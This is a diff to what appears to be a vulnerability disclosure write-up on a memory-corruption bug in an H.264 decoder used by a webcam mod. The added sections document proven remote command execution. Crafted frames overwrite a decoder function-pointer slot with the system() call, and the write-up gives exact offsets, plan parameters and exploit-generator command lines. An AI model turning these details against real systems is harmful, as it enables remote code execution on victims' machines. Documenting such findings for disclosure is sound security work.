@@ -45,6 +45,22 @@ j  ru.dimaskama.webcam.client.net.DecryptDecodeInboundS2CHandler.channelRead0(..
 
 The faulting address is `pData[0] + 0x3ab53d8` (picture buffer of the 130-byte stream); the instruction `mov qword ptr [rbp], r13` at `javah264.dll+0x92bc4` belongs to the 24-byte `pNzc[iMbXy]` zeroing in `WelsDecodeMbCavlcISlice` (`ST32A4(&pNzc[0..20], 0)`), reached from `WelsDecodeSlice` with the SVC subset-SPS geometry (`16×257` macroblocks) at `first_mb_in_slice = 4095`.
 
+## Command execution (known delta, 2026-12-20 03:34:51)
+
+The same path, two frames (`../evidence/live/pair_A.264`, 1,284 B + `pair_B.264`, 128 B): an I_PCM block at `kp = 4430` puts `ucrtbase!system` (`0x7ff87d32bae0`) into `ctx+325624` (`pGetI16x16LumaPredFunc[6]`) and `cd>m1` in row 0 of the I_PCM block at index 0; `pair_B` (prefix + IDR + I16 mode-2 at `kp`) calls the slot with the decoder-computed `pPred` as the argument → `system("cd>m1")` → `../evidence/live/m1` (56 B, `[REDACTED_PATH]\r\n`).
+
+| Item | Value |
+|---|---|
+| delta `ctx − pData[0]` | 1,092,528 (buffer 1) — read on the victim by the observer mod `wc-spy`; this is the precondition |
+| plan | `A=276, X=14, R=15, slotOff=8, kp=4430, H=277` (`python gen_pair.py 1092528 'cd>m1' 7ff87d32bae0 out 277`) |
+| evidence | `../evidence/live/run.log`, `q_tmp.txt` (queue: seq 3 `pair_A.264` +400 ms, seq 4 `pair_B.264`), `spy_base_13.log`, `spy_after_13.log` (`slot6=7ff87d32bae0`, `R00=cd>m1...`), `m1`, `SUCCESS.txt`, `hs_err_pid141464.log` (compiler-thread crash ~4 s after the marker) |
+
+The observer mod only reads pointers; the delta is random per launch, so the proven live execution is a known-delta one. A blind, delta-independent variant is feasible and was not pursued — see [../docs/FINDING.md §13](../docs/FINDING.md#13-remote-code-execution).
+
+## Command execution, second run (2026-12-22 23:26, slot `Chr_6`)
+
+The run recorded in `../images/rce-demo.gif`: fresh victim, attempt 48, `delta = 717,552` (buffer 1) — read by `wc-spy` at base time, with one extra base frame to land the crafted frame in buffer 1. `pair_A.264` (1,266 B): I_PCM@0 with `cd>rce` in row 0 + I_PCM@kp=3257 with `ucrtbase!system` in row 12 offset 0; `pair_B.264` (128 B): prefix + I16 mode 2 at `kp`. Plan `A=203, X=9, R=12, slotOff=0, kp=3257, H=204` — row 12 of the block is `pData[0] + 1,043,344 = ctx + 325,792` (`pGetIChromaPredFunc[6]`, `Chr_6`). `python gen4.py <base> 717552 'cd>rce' 7ff87d32bae0 out - 1 0` regenerates the pair byte-for-byte. Evidence: `../evidence/live/rce1222_*`; write-up: [../docs/FINDING.md §13.5](../docs/FINDING.md#135-second-live-proof-slot-chr_6-2026-12-22-232640-local).
+
 ## Payload construction (130 bytes)
 
 `mkpoc_live.py` builds a tiny stream with the same trick as `poc/mkpoc25.py`:
